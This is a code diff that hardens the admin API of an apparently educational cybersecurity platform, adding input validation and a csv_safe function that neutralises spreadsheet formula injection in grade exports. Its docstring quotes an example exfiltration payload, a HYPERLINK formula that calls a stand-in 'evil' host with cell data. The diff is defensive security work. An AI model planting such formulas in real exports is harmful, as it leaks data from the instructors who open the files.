@@ -28,12 +28,39 @@ from src.db.database import (
     AIInteraction,
     UserActivity,
 )
-from src.auth.routes import require_instructor, hash_password
+from src.auth.routes import require_instructor, hash_password, validate_username
 from src.reports.generator import generate_report
 from src.sandbox.manager import stop_scenario_container
 from datetime import datetime, timezone
 
 router = APIRouter()
+
+_USER_ROLES = {"student", "instructor"}
+_SKILL_LEVELS = {"beginner", "intermediate", "experienced"}
+_GRADE_EXPORT_FORMATS = {"canvas", "moodle"}
+_CSV_FORMULA_PREFIXES = ("=", "+", "-", "@", "\t", "\r")
+
+
+def csv_safe(value: object) -> object:
+    """Neutralise spreadsheet formula injection in a CSV cell.
+
+    Usernames and notes are written by students; a cell such as
+    ``=HYPERLINK("http://evil/?"&A1)`` would run as a formula when an instructor
+    opens the export in Excel/Sheets. Prefixing a quote makes it plain text.
+    Numbers pass through unchanged.
+    """
+    if isinstance(value, str) and value.startswith(_CSV_FORMULA_PREFIXES):
+        return "'" + value
+    return value
+
+
+def _validate_role_and_skill(role: str | None, skill_level: str | None) -> None:
+    if role is not None and role not in _USER_ROLES:
+        raise HTTPException(status_code=400, detail=f"role must be one of {sorted(_USER_ROLES)}")
+    if skill_level is not None and skill_level not in _SKILL_LEVELS:
+        raise HTTPException(
+            status_code=400, detail=f"skill_level must be one of {sorted(_SKILL_LEVELS)}"
+        )
 
 
 @router.get("/sessions")
@@ -208,6 +235,11 @@ async def create_user(
     db: AsyncSession = Depends(get_db),
     _: User = Depends(require_instructor),
 ) -> dict:
+    _validate_role_and_skill(body.role, body.skill_level)
+    try:
+        body.username = validate_username(body.username)
+    except ValueError as exc:
+        raise HTTPException(status_code=400, detail=str(exc)) from exc
     existing = await db.execute(select(User).where(User.username == body.username))
     if existing.scalar_one_or_none():
         raise HTTPException(status_code=400, detail="Username already exists")
@@ -241,6 +273,7 @@ async def update_user(
     if not user:
         raise HTTPException(status_code=404, detail="User not found")
 
+    _validate_role_and_skill(body.role or None, body.skill_level or None)
     if body.role:
         user.role = body.role
     if body.skill_level:
@@ -445,6 +478,12 @@ async def export_grades(
     import csv
     import io
 
+    format = format.lower()
+    if format not in _GRADE_EXPORT_FORMATS:
+        raise HTTPException(
+            status_code=400, detail=f"format must be one of {sorted(_GRADE_EXPORT_FORMATS)}"
+        )
+
     # fetch student sessions
     sessions_result = await db.execute(
         select(Session, User).join(User, Session.user_id == User.id).where(User.role == "student")
@@ -475,14 +514,17 @@ async def export_grades(
 
             writer.writerow(
                 [
-                    user.username,
-                    "Student",
-                    user.id,
-                    "University",
-                    "Cybersecurity",
-                    f"{user.username}@example.com",
-                    session.score,
-                    feedback,
+                    csv_safe(cell)
+                    for cell in (
+                        user.username,
+                        "Student",
+                        user.id,
+                        "University",
+                        "Cybersecurity",
+                        f"{user.username}@example.com",
+                        session.score,
+                        feedback,
+                    )
                 ]
             )
     else:  # canvas default
@@ -517,14 +559,17 @@ async def export_grades(
 
             writer.writerow(
                 [
-                    user.username,
-                    user.id,
-                    user.username,
-                    user.username,
-                    user.skill_level.capitalize() if user.skill_level else "Beginner",
-                    session.score,
-                    duration,
-                    adherence,
+                    csv_safe(cell)
+                    for cell in (
+                        user.username,
+                        user.id,
+                        user.username,
+                        user.username,
+                        user.skill_level.capitalize() if user.skill_level else "Beginner",
+                        session.score,
+                        duration,
+                        adherence,
+                    )
                 ]
             )
 
